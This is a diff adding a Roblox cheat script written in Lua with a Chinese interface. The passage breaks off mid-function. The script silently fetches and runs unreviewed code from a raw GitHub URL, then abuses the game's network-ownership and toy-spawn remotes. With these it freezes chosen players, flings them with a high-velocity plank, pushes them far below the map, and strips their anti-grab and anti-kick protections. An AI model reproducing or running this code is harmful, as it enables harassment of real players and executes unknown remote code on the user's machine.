@@ -1,0 +1,3196 @@
+pcall(function()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/zxzx02010201-lang/FTAP111111/10197622dabefc029228ee1aa0370ac39a4c8078/FTAP%20123"))()
+end)
+
+local aa = loadstring(game:HttpGet("https://raw.githubusercontent.com/jadpy/suki/refs/heads/main/orion"))()
+local aa1 = game:GetService("Players")
+local aa2 = game:GetService("ReplicatedStorage")
+local aa3 = game:GetService("RunService")
+local aa82 = game:GetService("Workspace")
+local HttpService = game:GetService("HttpService")
+
+local aa4 = aa1.LocalPlayer
+if not aa4 then return end
+
+local aa5 = aa2:WaitForChild("GrabEvents", 10)
+local menuToys = aa2:WaitForChild("MenuToys", 10)
+local aa10 = menuToys and menuToys:FindFirstChild("SpawnToyRemoteFunction")
+local destroyToyRemote = (menuToys and menuToys:FindFirstChild("DestroyToy")) or aa2:FindFirstChild("DestroyToy", true)
+local aa11 = aa5 and aa5:FindFirstChild("SetNetworkOwner")
+
+local aa6 = false
+local aa7_targets = { "", "" }
+local selectedMode = "滅世踢 👁"
+local infinitePlatformStandToggle = true
+local plankOrientationMode = "3. 原本"
+local spinKickToggle = false
+local spinKickAngle = 0
+local spinKickRadius = 10
+local spinKickSpeed = 4.5
+local targetOriginalPositions = {}
+local lastAppliedPlankMode = {}
+
+local destroyGucciActive = false
+local antiAntiKickActive = false
+
+local aa12 = { aa13 = false }
+local aa14 = { aa15_list = { nil, nil } }
+local aa16 = {}
+local frozenTargets = {}
+
+local voidTimeTracker = {}
+local removeGrabLineTimers = {}
+local lastTeleportTimes = {}
+local lastControlUpdateTimes = {}
+local spawningPalettes = {}
+local lastPaletteRefreshTimes = {}
+local anchorPositions = {}
+local platformStandTrackedPlayers = {}
+local isGrabbingNow = false
+
+local lastPaletteScanTime = 0
+local lastPlayerRefreshTime = 0
+
+local aa72_palettes = {}
+local aa72_rainbowToggle = false
+local CONFIG_FILE = "Orion_DestructionScript_Red_Optimized.json"
+
+local ALLOWED_BODY_MOVERS = {
+    SuctionBodyVelocity = true,
+    FaceGyro = true,
+}
+
+local DISABLED_HUMANOID_STATES = {
+    Enum.HumanoidStateType.Running,
+    Enum.HumanoidStateType.RunningNoPhysics,
+    Enum.HumanoidStateType.Jumping,
+    Enum.HumanoidStateType.Freefall,
+    Enum.HumanoidStateType.GettingUp,
+    Enum.HumanoidStateType.Swimming,
+    Enum.HumanoidStateType.Climbing,
+    Enum.HumanoidStateType.Ragdoll,
+    Enum.HumanoidStateType.FallingDown,
+    Enum.HumanoidStateType.StrafingNoPhysics,
+}
+
+local function waitForChildSafe(parent, name, timeout)
+    if not parent or not name then return nil end
+    return parent:FindFirstChild(name) or parent:WaitForChild(name, timeout or 5)
+end
+
+local function isTargetInActiveList(targetName)
+    if not targetName or targetName == "" then return false end
+    for _, name in ipairs(aa14.aa15_list) do
+        if name == targetName then
+            return true
+        end
+    end
+    return false
+end
+
+local function isTargetValid(target)
+    if not target or not target.Parent then return false end
+    local char = target.Character
+    if not char or not char.Parent then return false end
+    local hum = char:FindFirstChildOfClass("Humanoid")
+    local hrp = char:FindFirstChild("HumanoidRootPart")
+    return hum ~= nil and hum.Health > 0 and hrp ~= nil and hrp:IsA("BasePart")
+end
+
+local function claimPartOwner(part)
+    if aa11 and part and part:IsA("BasePart") and part:IsDescendantOf(workspace) then
+        pcall(function()
+            aa11:FireServer(part, part.CFrame)
+        end)
+    end
+end
+
+local function hasPartOwner(part)
+    if not part or not part.Parent then return false end
+    local po = part:FindFirstChild("PartOwner")
+    if not po then return false end
+    if po:IsA("ObjectValue") then
+        return po.Value == aa4
+    elseif po:IsA("StringValue") then
+        return po.Value == aa4.Name
+    end
+    return true
+end
+
+local function aa18()
+    local aa19 = {}
+    for _, aa20 in ipairs(aa1:GetPlayers()) do
+        if aa20 and aa20 ~= aa4 then
+            table.insert(aa19, aa20.DisplayName .. " (@" .. aa20.Name .. ")")
+        end
+    end
+    return aa19
+end
+
+local function aa21(aa22)
+    if type(aa22) ~= "string" or aa22 == "" then return nil end
+    for _, aa23 in ipairs(aa1:GetPlayers()) do
+        if aa23 and aa23 ~= aa4 then
+            local fullLabel = aa23.DisplayName .. " (@" .. aa23.Name .. ")"
+            if fullLabel == aa22 or aa23.Name == aa22 or aa22:find("@" .. aa23.Name, 1, true) then
+                return aa23
+            end
+        end
+    end
+    return nil
+end
+
+local function safeDestroyPalette(palette)
+    if not palette then return end
+    pcall(function()
+        if destroyToyRemote and palette:IsDescendantOf(workspace) then
+            if destroyToyRemote:IsA("RemoteFunction") then
+                destroyToyRemote:InvokeServer("PalletLightBrown")
+            elseif destroyToyRemote:IsA("RemoteEvent") then
+                destroyToyRemote:FireServer("PalletLightBrown")
+            end
+        end
+    end)
+    pcall(function()
+        if palette.Parent then
+            palette:Destroy()
+        end
+    end)
+end
+
+local function setHumanoidStatesEnabled(humanoid, enabled)
+    if not humanoid then return end
+    pcall(function()
+        for _, stateType in ipairs(DISABLED_HUMANOID_STATES) do
+            humanoid:SetStateEnabled(stateType, enabled)
+        end
+    end)
+end
+
+local function stopAnimatorTracks(animator, adjustSpeed)
+    if not animator then return end
+    for _, track in ipairs(animator:GetPlayingAnimationTracks()) do
+        pcall(function()
+            if adjustSpeed ~= nil then
+                track:AdjustSpeed(adjustSpeed)
+            end
+            if adjustSpeed == 0 or adjustSpeed == nil then
+                track:Stop(0)
+            end
+        end)
+    end
+end
+
+local function sanitizeCharacterDescendant(desc, zeroLinear, zeroAngular, disableCollide)
+    if desc:IsA("Motor6D") then
+        pcall(function() desc.Transform = CFrame.identity end)
+    elseif desc:IsA("AnimationController") then
+        stopAnimatorTracks(desc:FindFirstChildOfClass("Animator"), 0)
+    elseif desc:IsA("BasePart") then
+        pcall(function()
+            if disableCollide then
+                desc.CanCollide = false
+            end
+            if zeroLinear then
+                desc.AssemblyLinearVelocity = Vector3.zero
+            end
+            if zeroAngular then
+                desc.AssemblyAngularVelocity = Vector3.zero
+            end
+        end)
+    elseif not ALLOWED_BODY_MOVERS[desc.Name] and (
+        desc:IsA("BodyVelocity") or
+        desc:IsA("BodyAngularVelocity") or
+        desc:IsA("BodyGyro") or
+        desc:IsA("BodyPosition") or
+        desc:IsA("LinearVelocity") or
+        desc:IsA("AngularVelocity") or
+        desc:IsA("AlignPosition") or
+        desc:IsA("AlignOrientation")
+    ) then
+        pcall(function() desc:Destroy() end)
+    end
+end
+
+local function getOrCreateBodyVelocity(parent, name)
+    local bv = parent:FindFirstChild(name)
+    if not bv then
+        bv = Instance.new("BodyVelocity")
+        bv.Name = name
+        bv.MaxForce = Vector3.new(math.huge, math.huge, math.huge)
+        bv.Parent = parent
+    end
+    return bv:IsA("BodyVelocity") and bv or nil
+end
+
+local function getOrCreateFaceGyro(parent, lookPos)
+    local gyro = parent:FindFirstChild("FaceGyro")
+    if not gyro then
+        gyro = Instance.new("BodyGyro")
+        gyro.Name = "FaceGyro"
+        gyro.MaxTorque = Vector3.new(math.huge, math.huge, math.huge)
+        gyro.P = 20000
+        gyro.Parent = parent
+    end
+    if gyro:IsA("BodyGyro") then
+        pcall(function()
+            gyro.CFrame = CFrame.lookAt(parent.Position, lookPos)
+            parent.AssemblyAngularVelocity = Vector3.zero
+        end)
+    end
+end
+
+-- 🔒 深度強化凍結 / 恢復目標動作與關節姿態
+local function setTargetFrozenState(target, freeze)
+    if not target then return end
+    local char = target.Character
+    local hum = char and char:FindFirstChildOfClass("Humanoid")
+
+    if freeze then
+        local data = frozenTargets[target]
+        if not data then
+            data = {
+                WalkSpeed = (hum and hum.WalkSpeed > 0) and hum.WalkSpeed or 16,
+                JumpPower = (hum and hum.JumpPower > 0) and hum.JumpPower or 50,
+                JumpHeight = (hum and hum.JumpHeight > 0) and hum.JumpHeight or 7.2,
+                AutoRotate = hum and hum.AutoRotate or true,
+                connections = {},
+                disabledScripts = {},
+                boundAnimator = nil,
+                boundStateHum = nil,
+            }
+            frozenTargets[target] = data
+        end
+
+        if hum and hum.Health > 0 then
+            setHumanoidStatesEnabled(hum, false)
+            pcall(function()
+                hum.WalkSpeed = 0
+                hum.JumpPower = 0
+                hum.JumpHeight = 0
+                hum.AutoRotate = false
+                if infinitePlatformStandToggle then
+                    hum.PlatformStand = true
+                end
+                hum.Sit = true
+                hum:ChangeState(Enum.HumanoidStateType.Physics)
+            end)
+
+            if data.boundStateHum ~= hum then
+                data.boundStateHum = hum
+                local stateConn = hum.StateChanged:Connect(function(_, newState)
+                    if frozenTargets[target] and aa6 then
+                        if newState ~= Enum.HumanoidStateType.Physics and newState ~= Enum.HumanoidStateType.PlatformStand and newState ~= Enum.HumanoidStateType.Dead then
+                            pcall(function()
+                                if infinitePlatformStandToggle then
+                                    hum.PlatformStand = true
+                                end
+                                hum.Sit = true
+                                hum:ChangeState(Enum.HumanoidStateType.Physics)
+                            end)
+                        end
+                    end
+                end)
+                table.insert(data.connections, stateConn)
+            end
+
+            local animator = hum:FindFirstChildOfClass("Animator")
+            if animator then
+                stopAnimatorTracks(animator, 0)
+                if data.boundAnimator ~= animator then
+                    data.boundAnimator = animator
+                    local conn = animator.AnimationPlayed:Connect(function(track)
+                        if frozenTargets[target] and aa6 then
+                            pcall(function()
+                                track:AdjustSpeed(0)
+                                track:Stop(0)
+                            end)
+                        end
+                    end)
+                    table.insert(data.connections, conn)
+                end
+            end
+        end
+
+        if char then
+            local animateScript = char:FindFirstChild("Animate")
+            if animateScript and (animateScript:IsA("LocalScript") or animateScript:IsA("Script")) and not animateScript.Disabled then
+                pcall(function() animateScript.Disabled = true end)
+                table.insert(data.disabledScripts, animateScript)
+            end
+
+            for _, desc in ipairs(char:GetDescendants()) do
+                sanitizeCharacterDescendant(desc, true, true, true)
+            end
+        end
+    else
+        local saved = frozenTargets[target]
+        frozenTargets[target] = nil
+        if saved then
+            for _, conn in ipairs(saved.connections) do
+                pcall(function() conn:Disconnect() end)
+            end
+            for _, scr in ipairs(saved.disabledScripts) do
+                pcall(function()
+                    if scr and scr.Parent then
+                        scr.Disabled = false
+                    end
+                end)
+            end
+        end
+
+        if char then
+            local animateScript = char:FindFirstChild("Animate")
+            if animateScript and (animateScript:IsA("LocalScript") or animateScript:IsA("Script")) then
+                pcall(function() animateScript.Disabled = false end)
+            end
+
+            for _, desc in ipairs(char:GetDescendants()) do
+                if desc:IsA("BasePart") then
+                    pcall(function()
+                        if desc.Name ~= "HumanoidRootPart" then
+                            desc.CanCollide = true
+                        end
+                        desc.AssemblyLinearVelocity = Vector3.zero
+                        desc.AssemblyAngularVelocity = Vector3.zero
+                    end)
+                end
+            end
+
+            local hrp = char:FindFirstChild("HumanoidRootPart")
+            if hrp and hrp:IsA("BasePart") then
+                for _, forceName in ipairs({ "SuctionBodyVelocity", "FaceGyro" }) do
+                    local f = hrp:FindFirstChild(forceName)
+                    if f then pcall(function() f:Destroy() end) end
+                end
+            end
+        end
+
+        if hum and hum.Parent then
+            setHumanoidStatesEnabled(hum, true)
+            pcall(function()
+                hum.PlatformStand = false
+                hum.Sit = false
+                hum.AutoRotate = saved and saved.AutoRotate or true
+                if hum.Health > 0 then
+                    hum:ChangeState(Enum.HumanoidStateType.GettingUp)
+                end
+                hum.WalkSpeed = saved and saved.WalkSpeed or 16
+                if hum.UseJumpPower then
+                    hum.JumpPower = saved and saved.JumpPower or 50
+                else
+                    hum.JumpHeight = saved and saved.JumpHeight or 7.2
+                end
+            end)
+            stopAnimatorTracks(hum:FindFirstChildOfClass("Animator"), 1)
+        end
+    end
+end
+
+local function unfreezeAllTargets()
+    local toUnfreeze = {}
+    for target in pairs(frozenTargets) do
+        table.insert(toUnfreeze, target)
+    end
+    for _, target in ipairs(toUnfreeze) do
+        setTargetFrozenState(target, false)
+    end
+    table.clear(frozenTargets)
+end
+
+local function syncPlatformStandWithTargetList()
+    local activeSet = {}
+    for _, name in ipairs(aa14.aa15_list) do
+        if name and name ~= "" then
+            activeSet[name] = true
+        end
+    end
+
+    for trackedName in pairs(platformStandTrackedPlayers) do
+        if not activeSet[trackedName] or not aa6 then
+            platformStandTrackedPlayers[trackedName] = nil
+            local p = aa1:FindFirstChild(trackedName)
+            if p then
+                setTargetFrozenState(p, false)
+            end
+        end
+    end
+
+    if not aa6 then return end
+
+    for name in pairs(activeSet) do
+        platformStandTrackedPlayers[name] = true
+        local player = aa1:FindFirstChild(name)
+        if player then
+            setTargetFrozenState(player, true)
+        end
+    end
+end
+
+local function goToTargetAndGrab(targetPlayer, slotIdx)
+    if isGrabbingNow or not targetPlayer or not targetPlayer.Character then return end
+    if not isTargetInActiveList(targetPlayer.Name) then return end
+
+    local myChar = aa4.Character
+    local myHRP = myChar and myChar:FindFirstChild("HumanoidRootPart")
+    local myHum = myChar and myChar:FindFirstChildOfClass("Humanoid")
+    local targetHRP = targetPlayer.Character:FindFirstChild("HumanoidRootPart")
+
+    if not myHRP or not targetHRP or not myHRP:IsA("BasePart") or not targetHRP:IsA("BasePart") then return end
+
+    isGrabbingNow = true
+    local anchorCFrame = myHRP.CFrame
+    local wasPlatformStand = (myHum and myHum.PlatformStand) or false
+
+    pcall(function()
+        if not targetOriginalPositions[targetPlayer.Name] then
+            targetOriginalPositions[targetPlayer.Name] = targetHRP.Position
+        end
+
+        if aa6 then
+            platformStandTrackedPlayers[targetPlayer.Name] = true
+            setTargetFrozenState(targetPlayer, true)
+        end
+
+        if myHum then
+            myHum.PlatformStand = true
+        end
+
+        myHRP.AssemblyLinearVelocity = Vector3.zero
+        myHRP.AssemblyAngularVelocity = Vector3.zero
+        myHRP.CFrame = targetHRP.CFrame * CFrame.new(0, 0, -2.5)
+
+        for _ = 1, 5 do
+            if aa11 and targetHRP.Parent then
+                aa11:FireServer(targetHRP, targetHRP.CFrame)
+            end
+            task.wait(0.02)
+        end
+
+        for _ = 1, 3 do
+            if myHRP.Parent then
+                myHRP.AssemblyLinearVelocity = Vector3.zero
+                myHRP.AssemblyAngularVelocity = Vector3.zero
+                myHRP.CFrame = anchorCFrame
+            end
+            task.wait(0.02)
+        end
+
+        if slotIdx then
+            anchorPositions[slotIdx] = anchorCFrame.Position
+        end
+
+        if myHum and myHum.Parent then
+            myHum.PlatformStand = wasPlatformStand
+        end
+    end)
+
+    isGrabbingNow = false
+end
+
+local function spawnToy(toyName)
+    if not aa10 or not toyName then return nil end
+
+    local char = aa4.Character or aa4.CharacterAdded:Wait()
+    local hrp = char and char:FindFirstChild("HumanoidRootPart")
+    if not hrp or not hrp:IsA("BasePart") then return nil end
+
+    local inPlot = aa4:FindFirstChild("InPlot")
+    local inOwnedPlot = aa4:FindFirstChild("InOwnedPlot")
+    local canSpawnToy = aa4:FindFirstChild("CanSpawnToy")
+
+    local waitCount = 0
+    while (inPlot and inOwnedPlot and inPlot.Value and not inOwnedPlot.Value) and waitCount < 50 do
+        task.wait(0.1)
+        waitCount = waitCount + 1
+    end
+
+    waitCount = 0
+    while (canSpawnToy and not canSpawnToy.Value) and waitCount < 50 do
+        task.wait(0.1)
+        waitCount = waitCount + 1
+    end
+
+    local spawnCF = hrp.CFrame * CFrame.new(0, 14, 20)
+    local plotItems = workspace:FindFirstChild("PlotItems")
+    local toyFolder = workspace:FindFirstChild(aa4.Name .. "SpawnedInToys")
+        or (plotItems and plotItems:FindFirstChild("Plot1"))
+        or workspace
+
+    local spawnedObj = nil
+    local conn = toyFolder.ChildAdded:Connect(function(child)
+        if child and child.Name == toyName then
+            spawnedObj = child
+        end
+    end)
+
+    task.spawn(function()
+        pcall(function()
+            aa10:InvokeServer(toyName, spawnCF, Vector3.zero)
+        end)
+    end)
+
+    local startTime = tick()
+    repeat
+        task.wait(0.05)
+    until spawnedObj or (tick() - startTime) > 5
+
+    if conn then conn:Disconnect() end
+    return spawnedObj
+end
+
+local function ensurePaletteBodyVelocity(soundPart)
+    if not soundPart or not soundPart:IsA("BasePart") then return end
+    local bv = getOrCreateBodyVelocity(soundPart, "KickRagdollBV")
+    if bv then
+        pcall(function()
+            bv.MaxForce = Vector3.new(0, math.huge, 0)
+            bv.Velocity = Vector3.new(0, 1e9, 0)
+        end)
+    end
+end
+
+local function spawnKickPalette(idx)
+    if not idx or spawningPalettes[idx] then return nil end
+    spawningPalettes[idx] = true
+
+    local palette = spawnToy("PalletLightBrown")
+    if not palette then
+        spawningPalettes[idx] = false
+        return nil
+    end
+
+    local soundPart = waitForChildSafe(palette, "SoundPart", 5)
+    if not soundPart or not soundPart:IsA("BasePart") then
+        safeDestroyPalette(palette)
+        spawningPalettes[idx] = false
+        return nil
+    end
+
+    local retry = 0
+    repeat
+        claimPartOwner(soundPart)
+        task.wait(0.05)
+        retry = retry + 1
+    until hasPartOwner(soundPart) or not aa12.aa13 or retry > 80 or not soundPart.Parent
+
+    if not aa12.aa13 or not hasPartOwner(soundPart) then
+        safeDestroyPalette(palette)
+        spawningPalettes[idx] = false
+        return nil
+    end
+
+    for _, v in ipairs(palette:GetDescendants()) do
+        if v:IsA("BasePart") then
+            pcall(function()
+                v.CanCollide = false
+                v.Transparency = 0.8
+            end)
+        end
+    end
+
+    pcall(function() palette.Name = "RagdollPalete" end)
+    ensurePaletteBodyVelocity(soundPart)
+
+    spawningPalettes[idx] = false
+    return palette
+end
+
+local function applyPaletteRagdollPulse(idx, palette, targetRoot, targetHum, currentTime)
+    if not palette or not palette:IsDescendantOf(workspace) or not targetRoot then return end
+    local soundPart = palette:FindFirstChild("SoundPart")
+    if not soundPart or not soundPart:IsA("BasePart") then return end
+
+    for _, v in ipairs(palette:GetDescendants()) do
+        if v:IsA("BasePart") then
+            pcall(function() v.CanCollide = false end)
+        end
+    end
+    ensurePaletteBodyVelocity(soundPart)
+    claimPartOwner(soundPart)
+
+    local ragdolled = targetHum and targetHum:FindFirstChild("Ragdolled")
+    local isRagdolled = (ragdolled and ragdolled:IsA("BoolValue") and ragdolled.Value) or false
+    local lastRefresh = lastPaletteRefreshTimes[idx] or 0
+    local modeChanged = lastAppliedPlankMode[idx] ~= plankOrientationMode
+
+    if modeChanged or (not isRagdolled) or ((currentTime - lastRefresh) >= 0.06) then
+        pcall(function()
+            local baseCF = targetRoot.CFrame * CFrame.new(0, -1.5, 0)
+            if plankOrientationMode == "1. 直式" then
+                soundPart.CFrame = baseCF * CFrame.Angles(math.rad(90), 0, 0)
+            elseif plankOrientationMode == "2. 橫式" then
+                soundPart.CFrame = baseCF * CFrame.Angles(0, math.rad(90), 0)
+            else
+                soundPart.CFrame = baseCF
+            end
+            soundPart.AssemblyLinearVelocity = Vector3.zero
+            soundPart.AssemblyAngularVelocity = Vector3.zero
+            claimPartOwner(soundPart)
+        end)
+        lastAppliedPlankMode[idx] = plankOrientationMode
+        lastPaletteRefreshTimes[idx] = currentTime
+    end
+end
+
+local function setPlankModeInternal(mode)
+    plankOrientationMode = mode
+    lastAppliedPlankMode[1] = nil
+    lastAppliedPlankMode[2] = nil
+end
+
+local function hasGroundOrObstacleBelow(hrp, distance)
+    if not hrp or not hrp:IsA("BasePart") then return false end
+    distance = distance or 1000
+    local raycastParams = RaycastParams.new()
+    raycastParams.FilterType = Enum.RaycastFilterType.Exclude
+
+    local ignoreList = {}
+    if hrp.Parent then table.insert(ignoreList, hrp.Parent) end
+    if aa4.Character then table.insert(ignoreList, aa4.Character) end
+    raycastParams.FilterDescendantsInstances = ignoreList
+
+    local ok, result = pcall(function()
+        return workspace:Raycast(hrp.Position, Vector3.new(0, -distance, 0), raycastParams)
+    end)
+    return ok and (result ~= nil)
+end
+
+local function cleanupSingleTarget(targetName)
+    if not targetName then return end
+    voidTimeTracker[targetName] = nil
+    removeGrabLineTimers[targetName] = nil
+    lastTeleportTimes[targetName] = nil
+    lastControlUpdateTimes[targetName] = nil
+    targetOriginalPositions[targetName] = nil
+
+    if not isTargetInActiveList(targetName) then
+        platformStandTrackedPlayers[targetName] = nil
+        local p = aa1:FindFirstChild(targetName)
+        if p then
+            setTargetFrozenState(p, false)
+        end
+    end
+
+    for idx, name in ipairs(aa14.aa15_list) do
+        if name == targetName then
+            lastPaletteRefreshTimes[idx] = nil
+            lastAppliedPlankMode[idx] = nil
+            anchorPositions[idx] = nil
+            if aa72_palettes[idx] then
+                safeDestroyPalette(aa72_palettes[idx])
+                aa72_palettes[idx] = nil
+            end
+        end
+    end
+end
+
+local function cleanupTargetPhysics()
+    for idx, palette in pairs(aa72_palettes) do
+        if palette then safeDestroyPalette(palette) end
+        aa72_palettes[idx] = nil
+    end
+
+    unfreezeAllTargets()
+
+    spawningPalettes = {}
+    lastPaletteRefreshTimes = {}
+    lastAppliedPlankMode = {}
+    anchorPositions = {}
+    targetOriginalPositions = {}
+    voidTimeTracker = {}
+    removeGrabLineTimers = {}
+    lastTeleportTimes = {}
+    lastControlUpdateTimes = {}
+    lastPaletteScanTime = 0
+    isGrabbingNow = false
+
+    local playersToRelease = {}
+    for trackedName in pairs(platformStandTrackedPlayers) do
+        playersToRelease[trackedName] = true
+    end
+    for _, targetName in ipairs(aa14.aa15_list) do
+        if targetName then playersToRelease[targetName] = true end
+    end
+
+    for targetName in pairs(playersToRelease) do
+        platformStandTrackedPlayers[targetName] = nil
+        local p = aa1:FindFirstChild(targetName)
+        if p then setTargetFrozenState(p, false) end
+    end
+end
+
+local function cleanCharacterLines(model)
+    if not model then return end
+    for _, desc in ipairs(model:GetDescendants()) do
+        if desc:IsA("Beam") or tostring(desc.Name):find("GrabLine") or tostring(desc.Name):find("Line") then
+            pcall(function() desc:Destroy() end)
+        end
+    end
+end
+
+local function removeGrabLines(character)
+    if not character or not aa5 then return end
+    for _, remoteName in ipairs({ "DestroyGrabLine", "DestroyGrabLineOther" }) do
+        local remote = aa5:FindFirstChild(remoteName)
+        if remote then
+            pcall(function() remote:FireServer(character) end)
+        end
+    end
+    if character.Parent then cleanCharacterLines(character.Parent) end
+    if aa4.Character then cleanCharacterLines(aa4.Character) end
+end
+
+local function destroyPlayerGucci(targetPlayer)
+    if not targetPlayer or targetPlayer == aa4 then return false end
+    local toysFolder = aa82:FindFirstChild(targetPlayer.Name .. "SpawnedInToys")
+    if not toysFolder then return false end
+
+    for _, obj in ipairs(toysFolder:GetChildren()) do
+        if obj and obj.Name == "CreatureBlobman" then
+            local seat = obj:FindFirstChild("VehicleSeat") or obj:FindFirstChildWhichIsA("VehicleSeat", true)
+            local myChar = aa4.Character
+            local myHum = myChar and myChar:FindFirstChildOfClass("Humanoid")
+            local myRoot = myChar and myChar:FindFirstChild("HumanoidRootPart")
+            if seat and seat:IsA("VehicleSeat") and myHum and myRoot and myRoot:IsA("BasePart") then
+                local safeSpot = myRoot.CFrame
+                pcall(function()
+                    myRoot.CFrame = seat.CFrame
+                    myRoot.AssemblyLinearVelocity = Vector3.zero
+                    seat:Sit(myHum)
+                end)
+                task.wait(0.3)
+
+                if myHum.SeatPart == seat then
+                    pcall(function() myHum.Sit = false end)
+                    task.wait(0.1)
+                    pcall(function()
+                        if myRoot.Parent then myRoot.CFrame = safeSpot end
+                    end)
+                    task.wait(0.5)
+                    pcall(function()
+                        if obj.Parent then obj:Destroy() end
+                    end)
+                    return true
+                else
+                    pcall(function()
+                        if myRoot.Parent then myRoot.CFrame = safeSpot end
+                    end)
+                end
+            end
+        end
+    end
+    return false
+end
+
+local function StartDestroyGucciLoop()
+    while destroyGucciActive do
+        for _, targetName in ipairs(aa14.aa15_list) do
+            if targetName then
+                local player = aa1:FindFirstChild(targetName)
+                if player and player.Character then
+                    destroyPlayerGucci(player)
+                end
+            end
+        end
+        task.wait(2)
+    end
+end
+
+local function RemoveAntiKickFunction()
+    local toyNames = { "NinjaKunai", "SpookyCandle1", "ClockAlarm", "FoodDonut", "FoodPlate", "NinjaShuriken", "AntiKick" }
+    local setOwner = aa11
+
+    while antiAntiKickActive do
+        if not setOwner or not setOwner.Parent then
+            local grabEvents = aa2:FindFirstChild("GrabEvents")
+            setOwner = grabEvents and grabEvents:FindFirstChild("SetNetworkOwner")
+        end
+
+        if not setOwner then
+            task.wait(0.15)
+        else
+            for _, targetName in ipairs(aa14.aa15_list) do
+                if targetName then
+                    local target = aa1:FindFirstChild(targetName)
+                    local spawned = target and aa82:FindFirstChild(target.Name .. "SpawnedInToys")
+                    if spawned then
+                        for _, toyName in ipairs(toyNames) do
+                            local toy = spawned:FindFirstChild(toyName)
+                            local part = toy and toy:FindFirstChild("SoundPart")
+                            if part and part:IsA("BasePart") then
+                                pcall(function() setOwner:FireServer(part, part.CFrame) end)
+                                pcall(function()
+                                    if hasPartOwner(part) and part.Parent then
+                                        part.CFrame = CFrame.new(0, 1000, 0)
+                                    end
+                                end)
+                            end
+                        end
+                    end
+                end
+            end
+            task.wait(0.05)
+        end
+    end
+end
+
+local aa56 = aa:MakeWindow({ Name = "滅_世腳本👁", HidePremium = true, SaveConfig = false })
+local aa57 = aa56:MakeTab({ Name = "功能主頁😈", Icon = "rbxassetid://4483345998" })
+
+aa57:AddDropdown({
+    Name = "選擇模式（Mode）",
+    Default = "滅世踢 👁",
+    Options = { "滅世踢 👁", "擊殺模式 (推至10000格下)" },
+    Callback = function(val)
+        if val then selectedMode = val end
+        cleanupTargetPhysics()
+        syncPlatformStandWithTargetList()
+    end
+})
+
+aa57:AddToggle({
+    Name = "無限癱軟 (Infinity PlatformStand)",
+    Default = true,
+    Callback = function(state)
+        infinitePlatformStandToggle = state
+        syncPlatformStandWithTargetList()
+    end
+})
+
+aa57:AddDropdown({
+    Name = "木板狀態 (Plank Orientation)",
+    Default = "3. 原本",
+    Options = { "1. 直式", "2. 橫式", "3. 原本" },
+    Callback = function(val)
+        if val then setPlankModeInternal(val) end
+    end
+})
+
+aa57:AddToggle({
+    Name = "旋轉踢",
+    Default = false,
+    Callback = function(state)
+        spinKickToggle = state
+        if spinKickToggle then
+            for _, targetName in ipairs(aa14.aa15_list) do
+                if targetName and not targetOriginalPositions[targetName] then
+                    local tp = aa1:FindFirstChild(targetName)
+                    local tr = tp and tp.Character and tp.Character:FindFirstChild("HumanoidRootPart")
+                    if tr and tr:IsA("BasePart") then
+                        targetOriginalPositions[targetName] = tr.Position
+                    end
+                end
+            end
+        end
+    end
+})
+
+aa57:AddSlider({
+    Name = "旋轉範圍",
+    Min = 2,
+    Max = 50,
+    Default = spinKickRadius,
+    Color = Color3.fromRGB(220, 40, 40),
+    Increment = 1,
+    ValueName = "格",
+    Callback = function(val) spinKickRadius = val end
+})
+
+aa57:AddSlider({
+    Name = "旋轉速度",
+    Min = 1,
+    Max = 25,
+    Default = spinKickSpeed,
+    Color = Color3.fromRGB(220, 40, 40),
+    Increment = 0.5,
+    ValueName = "速",
+    Callback = function(val) spinKickSpeed = val end
+})
+
+aa57:AddToggle({
+    Name = "☆ 刪除目標超級防抓 (Anti-Grab / Clear Toys)",
+    Default = false,
+    Callback = function(state)
+        destroyGucciActive = state
+        if destroyGucciActive then task.spawn(StartDestroyGucciLoop) end
+    end
+})
+
+aa57:AddToggle({
+    Name = "☆ 刪除目標防踢/食物道具 (Remove Anti-Kick)",
+    Default = false,
+    Callback = function(state)
+        antiAntiKickActive = state
+        if antiAntiKickActive then task.spawn(RemoveAntiKickFunction) end
+    end
+})
+
+local targetDropdowns = {}
+
+local function clearTargetSlot(slotIdx)
+    local previousTargetName = aa14.aa15_list[slotIdx]
+    aa7_targets[slotIdx] = ""
+    aa14.aa15_list[slotIdx] = nil
+    if previousTargetName then
+        cleanupSingleTarget(previousTargetName)
+    end
+    syncPlatformStandWithTargetList()
+end
+
+for i = 1, 2 do
+    targetDropdowns[i] = aa57:AddDropdown({
+        Name = "Target Player " .. i,
+        Default = "",
+        Options = aa18(),
+        Callback = function(aa59)
+            local previousTargetName = aa14.aa15_list[i]
+
+            if not aa59 or aa59 == "" then
+                clearTargetSlot(i)
+                return
+            end
+
+            if aa7_targets[i] == aa59 then
+                if targetDropdowns[i] then
+                    pcall(function() targetDropdowns[i]:SetValue("") end)
+                end
+                clearTargetSlot(i)
+                return
+            end
+
+            aa7_targets[i] = aa59
+            local aa60 = aa21(aa59)
+            if aa60 then
+                aa14.aa15_list[i] = aa60.Name
+                if previousTargetName and previousTargetName ~= aa60.Name then
+                    cleanupSingleTarget(previousTargetName)
+                end
+
+                local myHRP = aa4.Character and aa4.Character:FindFirstChild("HumanoidRootPart")
+                if myHRP and myHRP:IsA("BasePart") then
+                    anchorPositions[i] = myHRP.Position
+                end
+
+                local tHRP = aa60.Character and aa60.Character:FindFirstChild("HumanoidRootPart")
+                if tHRP and tHRP:IsA("BasePart") then
+                    targetOriginalPositions[aa60.Name] = tHRP.Position
+                end
+
+                syncPlatformStandWithTargetList()
+
+                aa60.CharacterAdded:Connect(function(newChar)
+                    cleanupSingleTarget(aa60.Name)
+                    task.wait(0.2)
+                    local newHRP = newChar and newChar:FindFirstChild("HumanoidRootPart")
+                    if newHRP and newHRP:IsA("BasePart") then
+                        targetOriginalPositions[aa60.Name] = newHRP.Position
+                    end
+                    if aa6 and isTargetInActiveList(aa60.Name) then
+                        setTargetFrozenState(aa60, true)
+                    end
+                    task.wait(0.3)
+                    if aa6 and aa14.aa15_list[i] == aa60.Name then
+                        task.spawn(goToTargetAndGrab, aa60, i)
+                    end
+                end)
+            else
+                clearTargetSlot(i)
+            end
+        end
+    })
+end
+
+aa57:AddToggle({
+    Name = "開啟功能 (Execute)",
+    Default = false,
+    Callback = function(aa61)
+        aa6 = aa61
+        aa12.aa13 = aa61
+
+        cleanupTargetPhysics()
+
+        if aa6 then
+            syncPlatformStandWithTargetList()
+
+            local initHRP = aa4.Character and aa4.Character:FindFirstChild("HumanoidRootPart")
+            if initHRP and initHRP:IsA("BasePart") then
+                anchorPositions[1] = initHRP.Position
+                anchorPositions[2] = initHRP.Position
+            end
+
